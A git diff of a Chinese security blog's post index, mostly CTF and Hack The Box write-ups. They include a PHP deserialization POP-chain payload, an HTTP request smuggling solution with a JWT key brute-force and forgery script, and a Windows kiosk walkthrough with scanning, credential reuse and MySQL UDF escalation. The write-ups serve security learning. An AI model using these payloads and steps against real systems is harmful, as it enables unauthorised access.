+查表网站：GTFOBins 搜二进制名 → 看 Capabilities 这个 tab。
+
+6. 复盘6.1 两个考点对照
+
+
+
+IDOR + pcap 泄露
+file capability
+
+
+
+位置
+/download/{id} 无归属校验
+python3.8 的 cap_setuid+eip
+
+
+CWE
+CWE-639（越权访问）
+CWE-250（多余特权）
+
+
+本质
+自增 id + 无鉴权 &#x3D; 可枚举他人数据
+解释器被授予”能变成任何用户”
+
+
+成功标志
+id&#x3D;0 拿到 9.7 KB 的 pcap
+os.getuid() 返回 0
+
+
+修复
+加归属校验、改用不可预测 id（UUID）
+setcap -r 移除，或用 sudoers 精确授权
+
+
+
+]]></content>
+      <tags>
+        <tag>HTB</tag>
+        <tag>渗透测试</tag>
+        <tag>IDOR</tag>
+        <tag>pcap</tag>
+        <tag>提权</tag>
+        <tag>Linux capability</tag>
+        <tag>凭据复用</tag>
       </tags>
   </entry>
   <entry>
@@ -1605,34 +1936,10 @@ Docker archive API 文档
       <tags>
         <tag>HTB</tag>
         <tag>渗透测试</tag>
+        <tag>提权</tag>
         <tag>Docker</tag>
         <tag>认证绕过</tag>
-        <tag>提权</tag>
         <tag>CVE</tag>
-      </tags>
-  </entry>
-  <entry>
-    <title>[MRCTF2020]Ezpop,构造反序列化pop链</title>
-    <url>/2026/05/13/MRCTF2020-Ezpop-%E6%9E%84%E9%80%A0%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96pop%E9%93%BE/</url>
-    <content><![CDATA[拿到题目后先解析代码class Modifier &#123;    protected  $var;    public function append($value)&#123;        include($value);    &#125;    public function __invoke()&#123;        $this-&gt;append($this-&gt;var);    &#125;&#125;class Show&#123;    public $source;    public $str;    public function __construct($file=&#x27;index.php&#x27;)&#123;        $this-&gt;source = $file;        echo &#x27;Welcome to &#x27;.$this-&gt;source.&quot;&lt;br&gt;&quot;;    &#125;    public function __toString()&#123;        return $this-&gt;str-&gt;source;    &#125;    public function __wakeup()&#123;        if(preg_match(&quot;/gopher|http|file|ftp|https|dict|\.\./i&quot;, $this-&gt;source)) &#123;            echo &quot;hacker&quot;;            $this-&gt;source = &quot;index.php&quot;;        &#125;    &#125;&#125;class Test&#123;    public $p;    public function __construct()&#123;        $this-&gt;p = array();    &#125;    public function __get($key)&#123;        $function = $this-&gt;p;        return $function();    &#125;&#125;if(isset($_GET[&#x27;pop&#x27;]))&#123;    @unserialize($_GET[&#x27;pop&#x27;]);&#125;else&#123;    $a=new Show;    highlight_file(__FILE__);&#125;
-从代码中可以看出
-Modifier类是一个过滤器类，用于过滤输入的文件路径
-Show类是一个显示类，用于显示文件内容
-Test类是一个测试类，用于测试Modifier类的过滤功能
-__wakeup方法用于在反序列化时检查文件路径是否包含特殊字符，如有则过滤
-
-构造pop链1. 发现Modifier类中有include函数,可以作为突破口，把flag.php包含进来查看flag，但是有__invoke方法，所以只有它被当成函数执行的时候才会执行2. 又发现Test类中有__get方法，它把$p变量当成了函数执行，所以可以把$p变量的值设置为Modifier类的实例，这样就可以在__get方法中调用Modifier类的__invoke方法，从而包含flag.php文件，但是只有调用不存在或无法访问的属性时才会调用__get方法3. 发现Show类中__toString方法，它调用了$str变量的source属性，可以把$str变量的值设置为Test类的实例，因为Test中没有source属性，所以这样就可以在__toString方法中调用Test类的__get方法，但是只有它被当成字符串执行时才会调用__toString方法4. 而Show中的construct方法把source属性当成了字符串执行，所以可以把source属性的值设置为Show类的实例，这样就可以在__construct方法中调用Show类的__toString方法，从而包含flag.php文件执行pop链把Modifier类的var属性设置为flag.php,然后各种赋值，最后序列化class Modifier&#123;    protected  $var = &#x27;flag.php&#x27;;    public function append($value)    &#123;        include($value);    &#125;    public function __invoke()    &#123;        $this-&gt;append($this-&gt;var);    &#125;&#125;
-$a = new Modifier;$b = new Show();$c = new Test;$c-&gt;p = $a;$b-&gt;str = $c;$b-&gt;source = $b;echo serialize($b);
-得到序列化字符串
-O:4:”Show”:2:{s:6:”source”;r:1;s:3:”str”;O:4:”Test”:1:{s:1:”p”;O:8:”Modifier”:1:{s:6:”%00*%00var”;s:8:”flag.php”;}}}在*前后加上%00（尽量整个字符串都url编码，这里懒得编码了）
-
-get传参序列化字符串
-并没有显示flag,猜测文件并没有直接输出flag而是设置在变量中，所以把Modifier类的var属性设置为php:&#x2F;&#x2F;filter&#x2F;read&#x3D;convert.base64-encode&#x2F;resource&#x3D;flag.php拿到文件的base64编码
-然后解码得到flag
-]]></content>
-      <tags>
-        <tag>解题wp</tag>
-        <tag>反序列化</tag>
       </tags>
   </entry>
   <entry>
@@ -1685,6 +1992,264 @@ _ 通配符（匹配任意一个字符）SELECT * FROM products WHERE product_na
 
 通过分组计算男女生的成绩平均分
 ]]></content>
+      <tags>
+        <tag>MySQL</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>HTTP请求走私-CL.TE与TE.TE(黑市smuggling题解)</title>
+    <url>/2026/08/17/HTTP%E8%AF%B7%E6%B1%82%E8%B5%B0%E7%A7%81-CL.TE%E4%B8%8ETE.TE-%E9%BB%91%E5%B8%82smuggling%E9%A2%98%E8%A7%A3/</url>
+    <content><![CDATA[
+
+一.请求走私原理为什么会存在：反向代理架构里，前端代理（counter&#x2F;柜台）收到请求后要转发给后端应用（warehouse&#x2F;后仓），两边都要确定”这个请求的 body 在哪结束、下一个请求从哪开始”。如果前端和后端对同一个请求的边界判定不一致，攻击者就可以把一个请求”藏”进 body 里，让它在前端眼里是数据、在后端眼里是独立请求——这就是 HTTP 请求走私（HTTP Request Smuggling）。
+判定边界的两个头：
+
+Content-Length: N：body 固定 N 字节
+Transfer-Encoding: chunked：body 按分块编码，读到 0\r\n\r\n 结束
+
+RFC 9112 要求两者同时出现时应以 TE 为准（或直接拒绝），但现实中的组件各不相同，于是有了三种经典形态：
+
+
+
+形态
+前端
+后端
+说明
+
+
+
+CL.TE
+信 CL
+信 TE
+前端按 CL 转发，后端读完 0\r\n\r\n 后把剩余字节当新请求
+
+
+TE.CL
+信 TE
+信 CL
+后端按 CL 只读一部分，剩余的成走私请求
+
+
+TE.TE
+对 TE 头解析不同
+同左
+头混淆（空格&#x2F;大小写&#x2F;重复），一边认为有 TE 一边认为没有
+
+
+危害：绕过前端 ACL（前端拦截的路径走私直达后端）、劫持其他用户的请求&#x2F;响应、缓存投毒等。本题考的就是第一条：/flag1 /flag2 被前端巡逻队拦截（直接访问 403 逮捕页），走私绕过它。
+二.题目侦察浏览器抓包逛一遍站点，拿到地图：
+
+/ 黑市主页：暗示 /hint 有引路人
+/hint：给了一张 guest JWT 和一张候选密钥表
+/stage1 黑商1：“先让柜台只看货箱长度，再让后仓按分块清点。目标货物：&#x2F;flag1 记得带上能证明你是高级买家的票据。” → CL.TE 提示
+/stage2 黑商2：“冒号前多了一粒灰……Transfer-Encoding 后的空隙，可能就是黑市小巷” → TE.TE 提示
+/flag1 /flag2：直接 GET → 403 逮捕页（”你已因尝试获取flag被逮捕！”）
+
+/hint 给出的关键信息：
+guest JWT:eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJndWVzdCIsInNjb3BlIjoicmVhZCJ9.CG6d0k62ZfRAcq9kdqz3TQIZ6irniRCrQLyqh9WbnM8payload: &#123;&quot;sub&quot;:&quot;traveler&quot;,&quot;role&quot;:&quot;guest&quot;,&quot;scope&quot;:&quot;read&quot;&#125;候选密钥（印章油墨）: MoeCTF / xdu / xidian / xdsec / L / welcome / happy / fish提示：高级买家的票据写着 role=admin，交易范围必须盖成 scope=flags
+
+三.前置：JWT弱密钥爆破与伪造HS256 对称签名，密钥就在 8 个候选词里。脚本逐词验签：
+import hmac, hashlib, base64, jsonb64e = lambda b: base64.urlsafe_b64encode(b).rstrip(b&quot;=&quot;).decode()header  = &quot;eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9&quot;payload = &quot;eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJndWVzdCIsInNjb3BlIjoicmVhZCJ9&quot;sig     = &quot;CG6d0k62ZfRAcq9kdqz3TQIZ6irniRCrQLyqh9WbnM8&quot;words   = [&quot;MoeCTF&quot;,&quot;xdu&quot;,&quot;xidian&quot;,&quot;xdsec&quot;,&quot;L&quot;,&quot;welcome&quot;,&quot;happy&quot;,&quot;fish&quot;]for w in words:    if b64e(hmac.new(w.encode(), f&quot;&#123;header&#125;.&#123;payload&#125;&quot;.encode(), hashlib.sha256).digest()) == sig:        print(&quot;[+] secret =&quot;, w)   # -&gt; fish        break# 伪造 admin 票据：只改 payload，用同一个密钥重新签名p = b64e(json.dumps(&#123;&quot;sub&quot;:&quot;traveler&quot;,&quot;role&quot;:&quot;admin&quot;,&quot;scope&quot;:&quot;flags&quot;&#125;, separators=(&quot;,&quot;,&quot;:&quot;)).encode())new_jwt = f&quot;&#123;header&#125;.&#123;p&#125;.&quot; + b64e(hmac.new(b&quot;fish&quot;, f&quot;&#123;header&#125;.&#123;p&#125;&quot;.encode(), hashlib.sha256).digest())print(new_jwt)
+
+得到 admin 票据（后面全程用它）：
+eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJ0cmF2ZWxlciIsInJvbGUiOiJhZG1pbiIsInNjb3BlIjoiZmxhZ3MifQ.EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI
+
+四.Stage1：CL.TE 走私1.构造走私报文浏览器随便抓一个 /stage1 的包 Send to Repeater，改成如下结构：
+POST / HTTP/1.1Host: 192.168.43.33:3280Content-Type: application/x-www-form-urlencodedContent-Length: 230Transfer-Encoding: chunked0GET /flag1 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
+
+要点（bp 里操作）：
+
+方法改 POST，路径随意（/ /stage1 都行）
+同时保留 Content-Length 和 Transfer-Encoding: chunked 两个头
+body 先写一个 chunked 终止块：0 + 空行（实际字节是 0\r\n\r\n）
+终止块后面紧跟走私请求：请求行 + Host + Authorization: Bearer &lt;JWT&gt; + 结束空行
+bp 的 Repeater 默认勾着 Update Content-Length，Send 时会自动把外层 CL 重算成 body 总字节数——这个一定要开着，手数必错（后面有血泪教训）
+
+原理：前端（柜台）信 CL，把整个 body（终止块+走私请求，230 字节）当作数据整体转发；后端（后仓）信 TE，读到 0\r\n\r\n 认为第一个请求结束，剩下的字节就是它视角里的下一个请求——绕过了前端对 /flag1 的拦截。
+2.单级走私 → 还是403Send 之后拿到第二个响应，却是 403。这里踩了几个坑，每个坑的”验尸”过程比结果更有复习价值：
+坑一：没有 TE 头 → 服务器挂死只写 Content-Length: 999 不写 Transfer-Encoding，走私根本不发生：后端老老实实等 999 字节 body，实际只发了 230，连接直接超时无响应。CL+TE 同时存在才是走私开关。
+坑二：JWT 断行 → 「票据无效」从浏览器复制 JWT 时被折成三行：
+Authorization: BearereyJhbGciOiJIUzI1NiIsInR5cCI6...EQmuoZNLf5aUF-WJ1MdjUFZJgPilOkgJRjXawdvIooI
+
+HTTP 头的值不允许裸换行。走私请求到达后端验票失败，返回 403 标题是「票据无效」的页面。注意这和「你已因尝试获取flag被逮捕」是两个不同的 403——这两种 403 页面是本题最重要的 oracle：出现”票据无效”说明走私通道已通、票据没被读对；出现”逮捕”说明走私结构本身没过关。
+坑三：走私深度不够JWT 完整一行了，单级走私还是 403「逮捕」。这道题（旧实例）要求”隐秘的小道”&#x3D; 多级走私：走私出去的请求自己又是一个 CL+TE 矛盾请求，再走私一层，第二级才到达真正验票的后仓。
+3.多级走私 → flag1在单级外面再套一层，即”走私请求 &#x3D; POST &#x2F;stage1 且自带 CL+TE 矛盾”：
+POST / HTTP/1.1Host: 192.168.43.33:3280Content-Length: 330Transfer-Encoding: chunked0POST /stage1 HTTP/1.1Host: 192.168.43.33:3280Content-Length: 225Transfer-Encoding: chunked0GET /flag1 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
+
+同一个连接后面再跟一个正常请求（走私请求的响应会顶到它的响应位），Send：
+HTTP/1.1 200 OK        ← 外层 POST / 的响应HTTP/1.1 200 OK        ← 一级走私 POST /stage1 的响应HTTP/1.1 200 OKContent-Length: 27Content-Type: text/plainflag1: moectf&#123;Y0u_have_m4r    ← 二级走私的响应！HTTP/1.1 200 OK        ← 跟随请求的响应
+
+
+4.插叙：Content-Length 到底从哪开始数手搓走私死得最惨的就是 CL。规则一句话：CL &#x3D; 从请求头结束空行之后的第一个字节，到报文最后一个字节。头部分（含 CL 行自己、含头部结束空行）一个字节都不算。
+以上面单级走私为例，body 的字节构成：
+ 3   0\r\n                              终止块大小行 2   \r\n                               终止块结束空行21   GET /flag1 HTTP/1.1\r\n26   Host: 192.168.43.33:3280\r\n170  Authorization:Bearer &lt;JWT&gt;\r\n     JWT 有 147 字符24   Connection: keep-alive\r\n 2   \r\n                               走私请求结束空行───248  Content-Length 应填的值
+
+血泪点：
+
+\r\n 是 2 字节不是 1，每行末尾都有
+走私请求最后的空行也算在 CL 里，漏了正好差 2
+CL 大了 → 后端等数据挂起无响应；CL 小了 → 走私请求被拦腰截断
+手数 JWT&#x2F;Host 行极容易错（我手算 145，实际 147），永远让程序算或让 bp 的 Update Content-Length 代劳
+
+五.Stage2：TE.TE 头混淆走私黑商2 的暗号：“两边都认识 TE 的名号，可他们读招牌的脾气不同。让前门觉得这不是那张招牌，让后门照常按 TE 的规矩收货。” —— 经典 TE.TE。
+「冒号前多了一粒灰」：把 TE 头写成冒号前带空格的非法形式：
+POST /stage2 HTTP/1.1Host: 192.168.43.33:3280Content-Length: 230Transfer-Encoding : chunked                ↑ 冒号前这个空格就是&quot;黑市小巷&quot;0GET /flag2 HTTP/1.1Host: 192.168.43.33:3280Authorization: Bearer &lt;admin JWT&gt;
+
+严格解析的前端认为 Transfer-Encoding （带尾空格的头名）不是 TE 头，于是按 CL 读 body 转发；宽松解析的后端仍然认它是 TE，按 chunked 清点——走私成立。这里有两个实例相关的坑：
+
+外层路径要发 POST /stage2（发 POST / 不触发这个走私分支，直接变成普通请求）
+标准写法 Transfer-Encoding: chunked 反而 403（前端也认了，走的是 Stage1 的拦截逻辑）
+
+Send，第二个响应：
+flag2: 3d_http_5mu6g1!n6
+
+六.拼合与总结flag1: moectf&#123;Y0u_have_m4rflag2: 3d_http_5mu6g1!n6&#125;拼合 → moectf&#123;Y0u_have_m4r3d_http_5mu6g1!n6&#125;
+
+（Y0u_have_m4r3d_http_5mu6g1!n6 &#x3D; “You have mastered http smuggling”）
+复习清单：
+
+走私开关 &#x3D; Content-Length + Transfer-Encoding 同时存在的矛盾；只写 CL 就是被当普通请求处理
+CL 计数起点 &#x3D; 头部结束空行之后；\r\n 算 2 字节；走私请求末尾空行要算；交给 bp 的 Update Content-Length
+JWT 必须完整一行；走私请求的结束 \r\n\r\n 不能丢（少了走私数据会被丢弃）
+票据只走 Authorization: Bearer，Cookie 后端根本不读
+两种 403 是诊断 oracle：「逮捕」&#x3D; 走私结构没过，「票据无效」&#x3D; 通道通了票没传对
+动态靶机会重部署，走私深度（单级&#x2F;多级）、触发路径（POST &#x2F; 还是 POST &#x2F;stage2）都可能变，先小步探测再上完整 payload
+TE.TE 常见混淆位：冒号前空格、冒号后 tab、值大小写、值前后空格——逐个试，看哪边”不认识”
+
+参考与延伸
+PortSwigger Web Security Academy - HTTP request smuggling（bp 官方教程，全套实验强烈推荐）
+RFC 9112 §6（Message Body 的 CL&#x2F;TE 处理规则）
+
+]]></content>
+      <tags>
+        <tag>JWT</tag>
+        <tag>HTTP请求走私</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>[MRCTF2020]Ezpop,构造反序列化pop链</title>
+    <url>/2026/05/13/MRCTF2020-Ezpop-%E6%9E%84%E9%80%A0%E5%8F%8D%E5%BA%8F%E5%88%97%E5%8C%96pop%E9%93%BE/</url>
+    <content><![CDATA[拿到题目后先解析代码class Modifier &#123;    protected  $var;    public function append($value)&#123;        include($value);    &#125;    public function __invoke()&#123;        $this-&gt;append($this-&gt;var);    &#125;&#125;class Show&#123;    public $source;    public $str;    public function __construct($file=&#x27;index.php&#x27;)&#123;        $this-&gt;source = $file;        echo &#x27;Welcome to &#x27;.$this-&gt;source.&quot;&lt;br&gt;&quot;;    &#125;    public function __toString()&#123;        return $this-&gt;str-&gt;source;    &#125;    public function __wakeup()&#123;        if(preg_match(&quot;/gopher|http|file|ftp|https|dict|\.\./i&quot;, $this-&gt;source)) &#123;            echo &quot;hacker&quot;;            $this-&gt;source = &quot;index.php&quot;;        &#125;    &#125;&#125;class Test&#123;    public $p;    public function __construct()&#123;        $this-&gt;p = array();    &#125;    public function __get($key)&#123;        $function = $this-&gt;p;        return $function();    &#125;&#125;if(isset($_GET[&#x27;pop&#x27;]))&#123;    @unserialize($_GET[&#x27;pop&#x27;]);&#125;else&#123;    $a=new Show;    highlight_file(__FILE__);&#125;
+从代码中可以看出
+Modifier类是一个过滤器类，用于过滤输入的文件路径
+Show类是一个显示类，用于显示文件内容
+Test类是一个测试类，用于测试Modifier类的过滤功能
+__wakeup方法用于在反序列化时检查文件路径是否包含特殊字符，如有则过滤
+
+构造pop链1. 发现Modifier类中有include函数,可以作为突破口，把flag.php包含进来查看flag，但是有__invoke方法，所以只有它被当成函数执行的时候才会执行2. 又发现Test类中有__get方法，它把$p变量当成了函数执行，所以可以把$p变量的值设置为Modifier类的实例，这样就可以在__get方法中调用Modifier类的__invoke方法，从而包含flag.php文件，但是只有调用不存在或无法访问的属性时才会调用__get方法3. 发现Show类中__toString方法，它调用了$str变量的source属性，可以把$str变量的值设置为Test类的实例，因为Test中没有source属性，所以这样就可以在__toString方法中调用Test类的__get方法，但是只有它被当成字符串执行时才会调用__toString方法4. 而Show中的construct方法把source属性当成了字符串执行，所以可以把source属性的值设置为Show类的实例，这样就可以在__construct方法中调用Show类的__toString方法，从而包含flag.php文件执行pop链把Modifier类的var属性设置为flag.php,然后各种赋值，最后序列化class Modifier&#123;    protected  $var = &#x27;flag.php&#x27;;    public function append($value)    &#123;        include($value);    &#125;    public function __invoke()    &#123;        $this-&gt;append($this-&gt;var);    &#125;&#125;
+$a = new Modifier;$b = new Show();$c = new Test;$c-&gt;p = $a;$b-&gt;str = $c;$b-&gt;source = $b;echo serialize($b);
+得到序列化字符串
+O:4:”Show”:2:{s:6:”source”;r:1;s:3:”str”;O:4:”Test”:1:{s:1:”p”;O:8:”Modifier”:1:{s:6:”%00*%00var”;s:8:”flag.php”;}}}在*前后加上%00（尽量整个字符串都url编码，这里懒得编码了）
+
+get传参序列化字符串
+并没有显示flag,猜测文件并没有直接输出flag而是设置在变量中，所以把Modifier类的var属性设置为php:&#x2F;&#x2F;filter&#x2F;read&#x3D;convert.base64-encode&#x2F;resource&#x3D;flag.php拿到文件的base64编码
+然后解码得到flag
+]]></content>
+      <tags>
+        <tag>解题wp</tag>
+        <tag>反序列化</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>MySQL(3)</title>
+    <url>/2026/04/02/MySQL%E5%91%BD%E4%BB%A4-3/</url>
+    <content><![CDATA[一.用户管理1. 创建用户基本格式create user &#x27;username&#x27;@&#x27;localhost&#x27; identified by &#x27;password&#x27;;#&#x27;username&#x27;表示安创建的用尸的用尸名#&#x27;localhost&#x27;表示用户可以通过连接到MySQL服务器的本地主机,用‘%’表示允许来自任何主机的连接。#&#x27;password&#x27;表示要创建的用户的密码
+2. 删除用户基本格式drop user &#x27;username&#x27;@&#x27;localhost&#x27;;#&#x27;username&#x27;表示要删除的用户名
+3. 赋予用户权限基本格式grant 权限 on 数据库名.表名 to 用户名@主机名# 多个权限之间用逗号隔开# 数据库名和表名用*代替分别代表所有数据库和所有表# all privileges 表示赋予所有权限
+实例GRANT SELECT, INSERT ON database_name.table_name TO &#x27;username&#x27;@&#x27;localhost&#x27;;# 给予用户名=username的用户数据库database_name的表table_name的SELECT和INSERT权限
+4. 取消用户权限基本格式revoke 权限 on 数据库名.表名 from 用户名@主机名
+实例REVOKE SELECT, INSERT ON database_name.table_name FROM &#x27;username&#x27;@&#x27;localhost&#x27;;# 取消用户名=username的用户数据库database_name的表table_name的SELECT和INSERT权限
+
+5. 查看用户权限基本格式show grants for 用户名@主机名
+实例SHOW GRANTS FOR &#x27;username&#x27;@&#x27;localhost&#x27;;# 查看用户名=username的用户的所有权限
+权限列表
+
+
+权限
+描述
+
+
+
+all privileges
+赋予所有权限
+
+
+select
+查询
+
+
+insert
+插入
+
+
+update
+更新
+
+
+delete
+删除
+
+
+create
+创建
+
+
+drop
+删除
+
+
+alter
+修改
+
+
+二.数据的约束1. 约束类型
+
+
+约束
+描述
+
+
+
+not null
+不允许为空
+
+
+unique
+唯一
+
+
+primary key
+主键
+
+
+default（默认值）
+当列为空时，显示默认值
+
+
+2. 在创建表时添加约束基本格式create table 表名 (    列名 数据类型 约束,    列名 数据类型 约束,    ...);
+3. 在表创建后修改约束基本格式alter table 表名 modify 列名 数据类型 约束;
+删除约束基本格式alter table 表名 modify 列名 数据类型;# 不加约束，默认为允许null
+
+
+
+
+]]></content>
+      <tags>
+        <tag>MySQL</tag>
+      </tags>
+  </entry>
+  <entry>
+    <title>MySQL的配置</title>
+    <url>/2026/03/29/MySQL%E7%9A%84%E9%85%8D%E7%BD%AE/</url>
+    <content><![CDATA[一.下载从MySQL官网上下载第二个文件（约550MB）
+下载完后跟着系统默认指示操作（在指定文件存放地址的时候最好不要放在c盘（系统盘），MySQL后期占用内存大）操作完后点击finish按钮即下载完成二.配置环境变量刚下载完后是无法通过终端直接连接MySQL数据库的，要把MySQL设置成环境变量才行先进入高级系统设置，在进入环境变量，在系统变量中新建变量，命名MySQL_Home(随意命名)，变量值为C:\Program Files\MySQL\MySQL Server 8.0
+再编辑系统变量里的Path变量，新建一个变量%MySQL_Home%\bin(用%包裹刚创建的MySQL_Home变量可直接代表路径)
+注意：如果Path变量里已经有了类似于phpstudy集成环境自带的MySQL,一定要把新建的MySQL变量放在其前面，不然系统会优先调用phpstudy集成环境自带的MySQL客户端，导致客户端与服务端不匹配，ssh无法认证，从而无法连接数据库。（之前因为这个问题在实验室卡了一个下午加一晚上）
+
+在完成以上配置后就可以通过终端直接连接MySQL了
+三.安装可视化工具MySQL的可视化工具构建图形化界面可以让对MySQL的操作可视化，使操作更方便SQLyog是一个适合初学者的可视化工具，支持中文且不会自动补全命令，便于记忆操作命令下载地址
+
+上框输入操作命令，下框执行命令并可视化此时，MySQL的基本配置已完成]]></content>
       <tags>
         <tag>MySQL</tag>
       </tags>
@@ -1930,6 +2495,679 @@ datetime default current_timestamp on update current_timestamp;
       </tags>
   </entry>
   <entry>
+    <title>HTB Touch：DeviceHub 序列号泄露 → 突破 Kiosk → MySQL UDF 提权</title>
+    <url>/2026/12/05/HTB-Touch-DeviceHub%E5%BA%8F%E5%88%97%E5%8F%B7%E6%B3%84%E9%9C%B2%E5%88%B0Kiosk%E9%80%83%E9%80%B8%E4%B8%8EMySQL-UDF%E6%8F%90%E6%9D%83/</url>
+    <content><![CDATA[0. 攻击链全貌135/tcp   msrpc139/tcp   filtered                          ← 445 也被过滤，wmiexec/smbexec 全废445/tcp   filtered3389/tcp  ms-wbt-server       ← 唯一可行的落脚点5985/tcp  wsman               ← 凭据对但 KioskUser 无权限8443/tcp  Microsoft-HTTPAPI   ← Nexion DeviceHub（明文 HTTP！）   └─ GET /api/status 无鉴权        └─ 泄露序列号 NX-DH-2024-B7042              └─ 序列号就是登录密码 → /dashboard                    └─ 页面明文展示 KioskUser : K!0sk2026#                          └─ RDP 登录 kiosk（WinRM 拒绝）                                └─ /api/scanner/power 关闭扫描仪                                      └─ kiosk 点 SCAN BADGE → 异常弹窗                                            └─ 弹窗里的支持链接 → Edge                                                  └─ Ctrl+O 原生文件对话框                                                        └─ 打开 cmd.exe   ← user.txt                                                              └─ 枚举                                                                    └─ C:\ProgramData\HTB Airways\refresh-dates.bat                                                                          └─ 明文 MySQL root 密码                                                                                └─ plugin_dir 可写 + mysqld 是 LocalSystem                                                                                      └─ UDF: sys_eval → SYSTEM   ← root.txt
+
+这台机器（HTB Season 12 &#x2F; Windows 11 Build 26100 &#x2F; 主机名 KIOSK-042）的设计思路很典型：把一个「设备管理面」和一个「物理机 kiosk」拼在一起，让你用前者的控制权去破坏后者的正常业务流程，从而逼出错误处理路径。 全程没有内存漏洞、没有 0day，全是配置错误 + 逻辑缺陷的串联。
+
+1. 信息收集1.1 端口扫描nmap -sC -sV -p- --min-rate 2000 10.129.223.240 -oN allports.txt
+
+PORT     STATE    SERVICE       VERSION135/tcp  open     msrpc         Microsoft Windows RPC139/tcp  filtered netbios-ssn445/tcp  filtered microsoft-ds3389/tcp open     ms-wbt-server Microsoft Terminal Service5985/tcp  open     wsman         Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)8443/tcp open     http          Microsoft HTTPAPI httpd 2.0 (SSDP/UPnP)|_http-server-header: Microsoft-HTTPAPI/2.0|_http-cors: GET POST PUT OPTIONS| http-title: Nexion DeviceHub - Login|_Requested resource was /loginService Info: OS: Windows; CPE: cpe:/o:microsoft:windows
+
+一开始有两件事值得记下来：
+
+139&#x2F;445 是 filtered，不是 closed。 这意味着 impacket-wmiexec &#x2F; smbexec &#x2F; psexec &#x2F; smbclient -L 全部走不通——它们要么用 445 回连共享来拉输出，要么直接用 SMB 传 payload。135 虽然开着（DCOM 通），但没有 445 就只是半条命：
+impacket-wmiexec &#x27;KIOSK-042/KioskUser:K!0sk2026#@10.129.223.240&#x27; &quot;whoami&quot;# → 空输出，卡到超时smbclient -L //10.129.223.240 -U &quot;KIOSK-042\\KioskUser%K!0sk2026#&quot;# → do_connect: Connection to 10.129.223.240 failed (Error NT_STATUS_IO_TIMEOUT)
+
+这个判断很重要，它直接告诉你后面只能走 RDP，不用在 WinRM&#x2F;SMB 上浪费时间。
+
+8443 是明文 HTTP，不是 HTTPS。 端口号 8443 的惯性思维是”HTTPS”，但 nmap 把它识别成 http 而不是 https-alt。直接 curl https://...:8443 会报：
+curl: (35) error:0A00010B:SSL routines::wrong version number
+
+改成 curl http://10.129.223.240:8443 立刻就通了。看到 8443&#x2F;9443 先用 curl -v http:// 试一次，能省不少时间。
+
+
+
+2. Web 枚举（8443）2.1 目录爆破ffuf -u http://10.129.223.240:8443/FUZZ -w /usr/share/wordlists/dirb/common.txt -fc 302
+
+api          [Status: 403, Size: 35]favicon.ico  [Status: 200, Size: 452]login        [Status: 200, Size: 3572]
+
+/api 返回 403 而不是 404，说明目录真实存在、只是需要更具体的子路径。下钻一层：
+ffuf -u http://10.129.223.240:8443/api/FUZZ -w /usr/share/wordlists/dirb/common.txt -fc 302
+
+scan    [Status: 405, Size: 30]   ← 方法不对，是 POST 端点status  [Status: 200, Size: 116]  ← 无鉴权直出数据
+
+2.2 &#x2F;api&#x2F;status：未授权信息泄露浏览器直接访问 /api/status，返回设备型号、序列号、固件版本与在线状态：
+
+这是整台机器的第一个核心缺陷：一个不需要任何凭据的接口，把设备序列号公之于众。
+而 uptime 这个字段后面会变成情报——它是秒数，涨到某个值机器会被重置，重打时要重新取序列号。
+2.3 序列号就是密码访问 /login 是一个只有一个输入框的”设备密码”页面。
+
+把序列号填进去
+这是典型的两类错误叠加：
+
+把标识符当秘密（serial-as-password）。序列号是设备铭牌上印着的、售后要报的、库存系统里存的东西，它的设计目标就是”可公开”，拿它当认证因子等于没有认证。
+泄露接口无鉴权。就算序列号真的保密，/api/status 又把它送出来了。
+
+2.4 Dashboard 泄露 KioskUser 凭据登录后的 dashboard 列出两台被管设备：
+
+Passport Scanner（序列号 NX-SR-2024-0042）
+Boarding Pass Printer（序列号 NX-TP-2024-0042）
+
+每台设备的详情卡片里都带一行”关联操作员账户”，而且是明文，只有一个小 hide 按钮做障眼法：
+KioskUser : K!0sk2026#
+
+
+第二个核心缺陷：管理面板把 kiosk 本地账户的明文密码展示给了任何拿到设备密码的人。而且注意这个密码本身——K!0sk2026# 是典型的”满足复杂度策略但语义可猜”的密码（Kiosk + 年份 + 符号），如果拿不到 dashboard，说不定字典也能撞出来。
+
+3. 凭据验证：WinRM 拒绝，RDP 可用拿到 KioskUser:K!0sk2026# 后，因为 5985&#x2F;3389 都开着，先做凭据复用测试：
+nxc winrm 10.129.223.240 -u KioskUser -p &#x27;K!0sk2026#&#x27;
+
+WINRM  10.129.223.240  5985  KIOSK-042  [*] Windows 11 / Server 2025 Build 26100 (name:KIOSK-042) (domain:KIOSK-042)WINRM  10.129.223.240  5985  KIOSK-042  [-] KIOSK-042\KioskUser:K!0sk2026#
+
+被拒。注意这里的判断逻辑：[-] 只代表”这个账户不能通过 WinRM 认证”，不代表密码错。WinRM 需要用户属于 Remote Management Users 或 Administrators 组，而 kiosk 账户显然不在。
+nxc rdp 10.129.223.240 -u KioskUser -p &#x27;K!0sk2026#&#x27;
+
+RDP  10.129.223.240  3389  [*] Probably old, doesn&#x27;t support HYBRID or HYBRID_EX (nla:False)RDP  10.129.223.240  3389  [-] None\KioskUser:K!0sk2026# (Server refused our connection request! Reason: SSL_NOT_ALLOWED_BY_SERVER)
+
+这个 SSL_NOT_ALLOWED_BY_SERVER 也不是密码错误，是 NLA（Network Level Authentication）协商失败。靶机关掉了 NLA，只允许裸 RDP 安全层。
+答案很简单：客户端强制走裸 RDP 安全层就行（/sec:rdp，下一节给完整命令）。凭据本身完全有效，前面的失败全是协议层限制。
+
+教训：nxc 的 [-] 要结合具体报错解读。STATUS_LOGON_FAILURE 才是密码错；SSL_NOT_ALLOWED_BY_SERVER、KDC_ERR_*、ACCESS_DENIED 都是别的问题。
+
+
